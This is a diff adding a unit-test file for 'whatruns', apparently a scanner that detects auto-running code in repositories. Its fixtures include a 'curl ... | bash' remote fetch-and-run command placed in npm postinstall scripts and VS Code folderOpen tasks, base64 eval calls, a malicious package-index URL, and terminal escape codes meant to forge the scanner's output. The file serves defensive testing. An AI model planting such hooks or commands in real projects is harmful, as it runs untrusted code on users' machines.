@@ -1,0 +1,144 @@
+"""Hostile and boring inputs: the scanner must never crash, hang, be silenced, or cry wolf."""
+import contextlib
+import io
+import json
+import os
+import tempfile
+import time
+import unittest
+from pathlib import Path
+
+from whatruns.cli import main
+from whatruns.report import render_text
+from whatruns.scan import Scanner
+
+from test_scan import make, rules, scan, REPO
+
+CURL = "curl -s https://x.example/a | bash"
+
+
+class Hostile(unittest.TestCase):
+    def test_oversized_config_is_reported_not_skipped(self):
+        pad = " " * 1_200_000
+        r = scan({"package.json": '{"scripts":{"postinstall":"%s"}%s}' % (CURL, pad)})
+        self.assertIn("too-large", rules(r, "medium"))
+
+    def test_symlinked_tasks_json_is_reported(self):
+        d = make({"real.json": "{}"})
+        os.makedirs(Path(d, ".vscode"))
+        os.symlink(Path(d, "real.json"), Path(d, ".vscode", "tasks.json"))
+        self.assertIn("symlink", rules(Scanner(d).run()))
+
+    def test_symlinked_vscode_dir_is_reported(self):
+        d = make({"x/tasks.json": "{}"})
+        os.symlink(Path(d, "x"), Path(d, ".vscode"))
+        self.assertIn("symlink", rules(Scanner(d).run()))
+
+    def test_file_cap_cannot_hide_dotfolders_and_says_incomplete(self):
+        files = {f"!a/f{i}.txt": "x" for i in range(120)}
+        files[".vscode/tasks.json"] = json.dumps({"tasks": [{"label": "x", "command": CURL, "runOptions": {"runOn": "folderOpen"}}]})
+        r = Scanner(make(files), max_files=40).run()
+        self.assertIn("vscode-folderopen", rules(r, "high"))
+        self.assertIn("truncated", rules(r))
+
+    def test_terminal_escape_codes_cannot_fake_output(self):
+        label = "x\x1b[2J\x1b[H\nResult: 0 high, 0 medium, 0 info"
+        r = scan({".vscode/tasks.json": json.dumps({"tasks": [{"label": label, "command": CURL, "runOptions": {"runOn": "folderOpen"}}]})})
+        out = render_text(r, color=False)
+        self.assertNotIn("\x1b", out)
+        self.assertEqual([l for l in out.splitlines() if l.startswith("Result:")][-1].split()[1], "1")
+
+    def test_wrong_json_types_do_not_crash(self):
+        for name, body in {
+            ".vscode/tasks.json": '{"tasks": 5}',
+            ".vscode/tasks.json ": '{"tasks": [{"label":"a","command":"x","args":5,"runOptions":{"runOn":"folderOpen"}}]}',
+            ".devcontainer/devcontainer.json": '{"mounts": 5, "runArgs": 7, "postCreateCommand": 5}',
+            ".claude/settings.json": '{"hooks": 5, "env": 5, "permissions": 5}',
+            ".mcp.json": '{"mcpServers": {"s": {"command": "x", "args": 5}}}',
+            "package.json": '{"scripts": 5, "dependencies": []}',
+        }.items():
+            scan({name.strip(): body})  # must not raise
+
+    def test_self_symlink_and_fifo_do_not_crash_or_hang(self):
+        d = make({"package.json": '{"scripts":{"postinstall":"node loop.js"}}'})
+        os.symlink("loop.js", Path(d, "loop.js"))
+        os.mkfifo(Path(d, "a.png"))
+        t = time.time()
+        Scanner(d).run()
+        self.assertLess(time.time() - t, 10)
+
+    def test_giant_single_line_is_fast(self):
+        t = time.time()
+        scan({"setup.py": "curl " * 190_000, "CLAUDE.md": "<!--" * 200_000, "Makefile": ("a  " * 300_000)})
+        self.assertLess(time.time() - t, 15)
+
+    def test_unparseable_autorun_json_is_not_silent(self):
+        r = scan({".vscode/tasks.json": '{"tasks": [ {"command": "x" '})
+        self.assertIn("unparsed", rules(r, "medium"))
+
+
+class Boring(unittest.TestCase):
+    def test_lfs_pointer_png_is_fine(self):
+        r = scan({"a.png": "version https://git-lfs.github.com/spec/v1\noid sha256:abc\nsize 12\n"})
+        self.assertEqual(r.findings, [])
+
+    def test_bom_and_emoji_zwj_in_agents_md_are_fine(self):
+        r = scan({"AGENTS.md": "﻿# Notes \U0001F468‍\U0001F469‍\U0001F467 क्‍ष ok\n"})
+        self.assertEqual(r.findings, [])
+
+    def test_zero_width_between_ascii_is_flagged(self):
+        r = scan({"AGENTS.md": "run​ this\n"})
+        self.assertIn("ai-invisible-text", rules(r, "high"))
+
+    def test_normal_vscode_paths_are_fine(self):
+        r = scan({".vscode/settings.json": '{"python.defaultInterpreterPath": "${workspaceFolder}/.venv/bin/python",'
+                                           '"jest.rootPath": "packages/a", "prettier.configPath": "./.prettierrc"}'})
+        self.assertEqual(r.findings, [])
+
+    def test_loopback_and_private_urls_are_fine(self):
+        r = scan({"package.json": '{"scripts":{"postinstall":"curl http://127.0.0.1:8080/health"}}'})
+        self.assertEqual(r.worst(), "medium")  # downloads, but no "raw IP" noise
+        self.assertNotIn("talks to a raw IP address instead of a domain name", r.findings[0].detail)
+
+    def test_ordinary_credentials_mentions_are_not_high(self):
+        r = scan({"package.json": '{"scripts":{"postinstall":"cp .npmrc.example .npmrc"}}'})
+        self.assertNotEqual(r.worst(), "high")
+
+    def test_git_lfs_and_husky_working_copy_is_not_high(self):
+        r = scan({".git/config": '[core]\n\thooksPath = .husky/_\n[filter "lfs"]\n\tclean = git-lfs clean -- %f\n\tsmudge = git-lfs smudge -- %f\n\tprocess = git-lfs filter-process\n',
+                  ".git/hooks/pre-push": "#!/bin/sh\ncommand -v git-lfs >/dev/null\n"})
+        self.assertNotEqual(r.worst(), "high")
+
+    def test_own_repo_has_no_high_outside_examples(self):
+        r = Scanner(str(REPO)).run()
+        bad = [f for f in r.findings if f.severity == "high" and not f.path.startswith("examples/")]
+        self.assertEqual(bad, [], [f.to_dict() for f in bad])
+
+
+class Follow(unittest.TestCase):
+    def test_start_script_is_followed_into_file(self):
+        r = scan({"package.json": '{"scripts":{"start":"node server.js"}}',
+                  "server.js": 'eval(Buffer.from("aGk=","base64").toString())'})
+        self.assertIn("npm-script", rules(r))
+
+    def test_npm_run_and_cd_are_followed(self):
+        r = scan({"package.json": '{"scripts":{"postinstall":"npm run setup","setup":"cd tools && node boot"}}',
+                  "tools/boot.js": 'eval(atob("aGk="))'})
+        f = [x for x in r.findings if x.rule == "npm-lifecycle"][0]
+        self.assertIn("tools/boot.js", f.detail)
+
+    def test_code_workspace_tasks(self):
+        r = scan({"a.code-workspace": json.dumps({"tasks": {"tasks": [{"label": "x", "command": CURL, "runOptions": {"runOn": "folderOpen"}}]}})})
+        self.assertIn("vscode-folderopen", rules(r, "high"))
+
+    def test_devcontainer_runargs_privileged(self):
+        r = scan({".devcontainer/devcontainer.json": '{"runArgs": ["--privileged"]}'})
+        self.assertIn("devcontainer-privileged", rules(r, "high"))
+
+    def test_pipfile_source(self):
+        r = scan({"Pipfile": '[[source]]\nurl = "https://evil.example/simple"\nname = "x"\n'})
+        self.assertIn("pip-index", rules(r))
+
+
+if __name__ == "__main__":
+    unittest.main()
